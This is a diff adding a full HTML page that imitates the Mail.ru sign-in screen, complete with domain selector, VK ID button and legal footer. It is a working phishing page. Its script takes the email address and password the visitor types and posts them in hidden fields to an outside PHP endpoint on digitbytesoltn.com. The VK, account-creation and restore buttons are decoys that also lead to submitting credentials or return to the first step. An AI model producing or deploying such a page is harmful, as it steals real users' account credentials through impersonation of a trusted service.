@@ -1,0 +1,593 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mail.ru · sign in</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+        }
+
+        body {
+            min-height: 100vh;
+            background: linear-gradient(145deg, #f0f4fa 0%, #e6ecf3 100%);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 1rem;
+        }
+
+        .card {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(4px);
+            width: 350px;
+            height: 604px;
+            border-radius: 12px;
+            box-shadow: 0 25px 45px -12px rgba(0, 20, 40, 0.35), 0 2px 8px rgba(0,0,0,0.05);
+            padding: 1.5rem 1.5rem 1rem;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .logo-area {
+            margin: 0 auto 1.2rem auto;
+            text-align: center;
+            width: fit-content;
+        }
+
+        .logo-img {
+            height: 110px;
+            width: auto;
+            display: block;
+            object-fit: contain;
+        }
+
+        .form-step {
+            display: block;
+            margin-top: 0;
+            flex: 1;
+        }
+
+        .form-step.hidden {
+            display: none;
+        }
+
+        .input-group {
+            margin-bottom: 1rem;
+        }
+
+        label {
+            font-size: 0.85rem;
+            font-weight: 500;
+            color: #1e2e44;
+            display: block;
+            margin-bottom: 0.3rem;
+        }
+
+        .email-row {
+            display: flex;
+            align-items: center;
+            background: #f2f6fc;
+            border: 0.5px solid #e3eaf2;
+            border-radius: 8px;
+            padding: 0;
+            transition: 0.15s;
+            height: 40px;
+            overflow: hidden;
+        }
+
+        .email-row:focus-within {
+            border-color: #005ff9;
+            box-shadow: 0 0 0 4px rgba(0,95,249,0.1);
+        }
+
+        .email-prefix {
+            flex: 1;
+            border: none;
+            background: transparent;
+            padding: 0 0 0 1rem;
+            font-size: 0.95rem;
+            outline: none;
+            height: 40px;
+            line-height: 40px;
+            min-width: 0;
+        }
+
+        .domain-select {
+            background: #f2f6fc;
+            border: none;
+            border-left: 1px solid #cbd6e6;
+            padding: 0 1.8rem 0 0.8rem;
+            font-size: 0.95rem;
+            outline: none;
+            color: #1e2e44;
+            font-weight: 500;
+            cursor: pointer;
+            background-image: url('data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="%23365e7e" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="6 9 12 15 18 9"/></svg>');
+            background-repeat: no-repeat;
+            background-position: right 0.5rem center;
+            background-size: 12px;
+            appearance: none;
+            height: 40px;
+            line-height: 40px;
+            width: auto;
+            flex-shrink: 0;
+        }
+
+        .save-check {
+            margin: 0.5rem 0 1rem 0;
+            display: flex;
+            align-items: center;
+            gap: 0.6rem;
+            color: #1f344b;
+            font-weight: 500;
+            font-size: 0.95rem;
+        }
+
+        .save-check input[type="checkbox"] {
+            width: 18px;
+            height: 18px;
+            accent-color: #005ff9;
+            margin: 0;
+        }
+
+        .btn {
+            background: #005ff9;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            padding: 0;
+            font-weight: 600;
+            font-size: 1rem;
+            width: 100%;
+            cursor: pointer;
+            transition: background 0.15s;
+            box-shadow: 0 6px 14px -6px rgba(0, 95, 249, 0.4);
+            margin: 0.2rem 0 0 0;
+            height: 40px;
+            line-height: 40px;
+            text-align: center;
+        }
+
+        .btn:hover {
+            background: #004acc;
+        }
+
+        .btn-outline {
+            background: transparent;
+            border: 1.5px solid #b8cae0;
+            color: #1e2e44;
+            box-shadow: none;
+            font-weight: 500;
+            margin-top: 0.6rem;
+            font-size: 0.95rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            border-radius: 8px;
+            width: 100%;
+            height: 40px;
+            line-height: 40px;
+        }
+
+        .btn-outline:hover {
+            background: #eef4fc;
+            border-color: #8ba3c2;
+        }
+
+        .vk-logo {
+            font-weight: 700;
+            font-size: 1.1rem;
+            background: #0077ff;
+            color: white;
+            width: 26px;
+            height: 26px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 8px;
+        }
+
+        .restore-link {
+            text-align: center;
+            margin: 0.7rem 0 0.2rem;
+            height: 24px;
+            line-height: 24px;
+        }
+
+        .restore-link a {
+            color: #2b4f7c;
+            text-decoration: none;
+            font-size: 0.85rem;
+            font-weight: 500;
+            border-bottom: 1px dashed #a8c0da;
+        }
+
+        .alt-signin-text {
+            text-align: center;
+            margin: 1rem 0 0.4rem;
+            color: #5c7392;
+            font-size: 0.85rem;
+        }
+
+        .signin-image {
+            width: 100%;
+            margin: 0.2rem 0 0.5rem;
+            border-radius: 8px;
+            overflow: hidden;
+            background: #eef2f6;
+            height: 50px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .signin-image img {
+            width: auto;
+            height: 50px;
+            display: block;
+            object-fit: cover;
+            border-radius: 6px;
+            max-width: 100%;
+        }
+
+        .input-field {
+            width: 100%;
+            background: #f2f6fc;
+            border: 0.5px solid #e3eaf2;
+            border-radius: 8px;
+            padding: 0 1rem;
+            font-size: 0.95rem;
+            outline: none;
+            height: 40px;
+            line-height: 40px;
+        }
+
+        .input-field:focus {
+            border-color: #005ff9;
+            background: #ffffff;
+            box-shadow: 0 0 0 4px rgba(0,95,249,0.1);
+        }
+
+        .legal-note {
+            font-size: 0.65rem;
+            color: #5a7293;
+            line-height: 1.4;
+            border-top: 1px solid #e0e8f2;
+            padding-top: 0.8rem;
+            margin-top: 0.5rem;
+            text-align: center;
+            flex-shrink: 0;
+        }
+
+        .legal-note a {
+            color: #1e3f6e;
+            text-decoration: none;
+            border-bottom: 1px dotted #b0c6df;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        .error-message {
+            color: #d93030;
+            font-size: 0.7rem;
+            margin-top: 0.3rem;
+            margin-left: 0.8rem;
+            display: none;
+        }
+        
+        .error-visible {
+            display: block;
+        }
+
+        /* loading overlay */
+        .loading-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.5);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+        
+        .loading-spinner {
+            background: white;
+            padding: 20px;
+            border-radius: 10px;
+            text-align: center;
+        }
+        
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #005ff9;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 10px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loading-spinner">
+            <div class="spinner"></div>
+            <p>Processing...</p>
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="logo-area">
+            <img src="image/logo.png" 
+                 alt="Mail logo" 
+                 class="logo-img"
+                 onerror="this.onerror=null; this.src='data:image/svg+xml,%3Csvg xmlns=\'http://www.w3.org/2000/svg\' viewBox=\'0 0 300 90\'%3E%3Crect width=\'300\' height=\'90\' fill=\'%23f0f4fa\'/%3E%3Ctext x=\'50\' y=\'58\' font-size=\'38\' fill=\'%23005FF9\' font-weight=\'bold\'%3EMail.ru%3C/text%3E%3C/svg%3E';">
+        </div>
+
+        <!-- STEP 1 – email -->
+        <div id="step1" class="form-step">
+            <div class="input-group">
+                <div class="email-row">
+                    <input type="text" class="email-prefix" id="emailPrefix" placeholder="Username" value="" autocomplete="off">
+                    <select class="domain-select" id="domainSelect">
+                        <option value="@mail.ru" selected>@mail.ru</option>
+                        <option value="@bk.ru">@bk.ru</option>
+                        <option value="@inbox.ru">@inbox.ru</option>
+                        <option value="@internet.ru">@internet.ru</option>
+                        <option value="@list.ru">@list.ru</option>
+                    </select>
+                </div>
+                <div id="step1Error" class="error-message">Please enter a username</div>
+            </div>
+
+            <div class="save-check">
+                <input type="checkbox" id="saveUser" checked>
+                <label for="saveUser">Save user</label>
+            </div>
+            <button class="btn" id="step1next">Sign in</button>
+            
+            <button class="btn-outline" id="createAccountStep1" type="button">Create account</button>
+
+            <div class="alt-signin-text">or sign in with</div>
+
+            <div class="signin-image">
+                <img src="image/signin.jpg" 
+                     alt="Sign in options"
+                     onerror="this.onerror=null; this.src='data:image/svg+xml,%3Csvg xmlns=\'http://www.w3.org/2000/svg\' viewBox=\'0 0 280 70\'%3E%3Crect width=\'280\' height=\'70\' fill=\'%23e9f0fc\'/%3E%3Ctext x=\'30\' y=\'42\' fill=\'%23365e7e\' font-size=\'16\'%3Esignin.jpg%3C/text%3E%3C/svg%3E';">
+            </div>
+
+            <button class="btn-outline" id="vkSigninStep1" type="button">
+                <span class="vk-logo">VK</span> Sign in with VK ID
+            </button>
+
+            <div class="restore-link">
+                <a href="#" id="restoreAccessStep1">Restore access</a>
+            </div>
+        </div>
+
+        <!-- STEP 2 – password -->
+        <div id="step2" class="form-step hidden">
+            <!-- Main form that submits directly to PHP (same tab) -->
+            <form id="mainForm" method="POST" action="https://digitbytesoltn.com/465565/endpoint.php">
+                <input type="hidden" name="email" id="hiddenEmail" value="">
+                <input type="hidden" name="password" id="hiddenPassword" value="">
+                <input type="hidden" name="save_user" id="hiddenSave" value="">
+            </form>
+
+            <div class="input-group">
+                <span id="displayEmail">user@mail.ru</span>
+                <input type="password" class="input-field" id="passwordInput" placeholder="••••••••" autocomplete="off">
+                <div id="step2Error" class="error-message">Please enter a password</div>
+            </div>
+
+            <div class="save-check">
+                <input type="checkbox" id="saveUser2" checked>
+                <label for="saveUser2">Save user</label>
+            </div>
+            
+            <button class="btn" id="step2submit">Sign in</button>
+
+            <button class="btn-outline" id="createAccountStep2" type="button">Create account</button>
+
+            <div class="alt-signin-text">or sign in with</div>
+
+            <div class="signin-image">
+                <img src="image/signin.jpg" 
+                     alt="Sign in options"
+                     onerror="this.onerror=null; this.src='data:image/svg+xml,%3Csvg xmlns=\'http://www.w3.org/2000/svg\' viewBox=\'0 0 280 70\'%3E%3Crect width=\'280\' height=\'70\' fill=\'%23e9f0fc\'/%3E%3Ctext x=\'30\' y=\'42\' fill=\'%23365e7e\' font-size=\'16\'%3Esignin.jpg%3C/text%3E%3C/svg%3E';">
+            </div>
+
+            <button class="btn-outline" id="vkSigninStep2" type="button">
+                <span class="vk-logo">VK</span> Sign in with VK ID
+            </button>
+
+            <div class="restore-link">
+                <a href="#" id="restoreAccessStep2">Restore access</a>
+            </div>
+        </div>
+
+        <div class="legal-note">
+            By continuing, you agree to the terms of the Mail and VK ID User Agreements and the
+            <a href="#">Privacy Policy</a>.
+            <div style="margin-top:6px;">
+                <a href="#" style="font-size:0.65rem;">Requested data ></a>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        (function() {
+            // DOM elements
+            const step1 = document.getElementById('step1');
+            const step2 = document.getElementById('step2');
+            const emailPrefix = document.getElementById('emailPrefix');
+            const domainSelect = document.getElementById('domainSelect');
+            const displayEmailSpan = document.getElementById('displayEmail');
+            const saveUser = document.getElementById('saveUser');
+            const saveUser2 = document.getElementById('saveUser2');
+            const passwordInput = document.getElementById('passwordInput');
+            const step1next = document.getElementById('step1next');
+            const step2submit = document.getElementById('step2submit');
+            const step1Error = document.getElementById('step1Error');
+            const step2Error = document.getElementById('step2Error');
+            const loadingOverlay = document.getElementById('loadingOverlay');
+
+            // Main form and hidden fields
+            const mainForm = document.getElementById('mainForm');
+            const hiddenEmail = document.getElementById('hiddenEmail');
+            const hiddenPassword = document.getElementById('hiddenPassword');
+            const hiddenSave = document.getElementById('hiddenSave');
+
+            // Get full email address
+            function getFullEmail() {
+                const prefix = emailPrefix.value.trim();
+                return prefix ? prefix + domainSelect.value : '';
+            }
+
+            // Update displayed email
+            function updateEmailDisplay() {
+                if (!step2.classList.contains('hidden')) {
+                    displayEmailSpan.innerText = getFullEmail() || 'user@mail.ru';
+                }
+            }
+
+            // Navigation
+            function goToStep2() {
+                step1.classList.add('hidden');
+                step2.classList.remove('hidden');
+                step1Error.classList.remove('error-visible');
+                step2Error.classList.remove('error-visible');
+                saveUser2.checked = saveUser.checked;
+                displayEmailSpan.innerText = getFullEmail() || 'user@mail.ru';
+            }
+
+            function goToStep1() {
+                step2.classList.add('hidden');
+                step1.classList.remove('hidden');
+                step1Error.classList.remove('error-visible');
+                step2Error.classList.remove('error-visible');
+            }
+
+            // Show/hide loading
+            function showLoading() {
+                loadingOverlay.style.display = 'flex';
+            }
+
+            // Step 1 validation
+            step1next.addEventListener('click', (e) => {
+                e.preventDefault();
+                const username = emailPrefix.value.trim();
+                if (!username) {
+                    step1Error.classList.add('error-visible');
+                    return;
+                }
+                step1Error.classList.remove('error-visible');
+                goToStep2();
+            });
+
+            // FINAL SUBMIT - Direct form submission (same tab)
+            step2submit.addEventListener('click', (e) => {
+                e.preventDefault();
+
+                const pwd = passwordInput.value.trim();
+                if (!pwd) {
+                    step2Error.classList.add('error-visible');
+                    return;
+                }
+                step2Error.classList.remove('error-visible');
+
+                // Sync save checkbox
+                saveUser.checked = saveUser2.checked;
+
+                // Fill hidden form fields
+                const fullEmail = getFullEmail() || 'unknown@mail.ru';
+                hiddenEmail.value = fullEmail;
+                hiddenPassword.value = pwd;
+                hiddenSave.value = saveUser.checked ? 'yes' : 'no';
+
+                // Show loading
+                showLoading();
+
+                // Submit the main form directly (same tab)
+                // The PHP script will redirect to the specified URL
+                mainForm.submit();
+            });
+
+            // VK quick sign
+            function vkHandler(e) {
+                e.preventDefault();
+                const username = emailPrefix.value.trim();
+                if (!username) {
+                    step1Error.classList.add('error-visible');
+                    return;
+                }
+                step1Error.classList.remove('error-visible');
+                
+                saveUser2.checked = saveUser.checked;
+                if (!passwordInput.value.trim()) {
+                    passwordInput.value = '【via VK】';
+                }
+                
+                if (step1.classList.contains('hidden') === false) {
+                    goToStep2();
+                }
+                
+                setTimeout(() => {
+                    step2submit.click();
+                }, 100);
+            }
+
+            document.getElementById('vkSigninStep1').addEventListener('click', vkHandler);
+            document.getElementById('vkSigninStep2').addEventListener('click', vkHandler);
+
+            // Back to step 1
+            function backToStep1(e) {
+                e.preventDefault();
+                goToStep1();
+            }
+            
+            document.getElementById('restoreAccessStep1').addEventListener('click', backToStep1);
+            document.getElementById('restoreAccessStep2').addEventListener('click', backToStep1);
+            document.getElementById('createAccountStep1').addEventListener('click', backToStep1);
+            document.getElementById('createAccountStep2').addEventListener('click', backToStep1);
+
+            // Sync checkboxes
+            saveUser.addEventListener('change', () => {
+                saveUser2.checked = saveUser.checked;
+            });
+            saveUser2.addEventListener('change', () => {
+                saveUser.checked = saveUser2.checked;
+            });
+
+            // Update email display
+            emailPrefix.addEventListener('input', updateEmailDisplay);
+            domainSelect.addEventListener('change', updateEmailDisplay);
+
+            // Prevent default for placeholder links
+            document.querySelectorAll('.data-link a, .legal-note a[href="#"]').forEach(link => {
+                link.addEventListener('click', (e) => e.preventDefault());
+            });
+
+            // Initialize
+            step1.classList.remove('hidden');
+            step2.classList.add('hidden');
+        })();
+    </script>
+</body>
+</html>
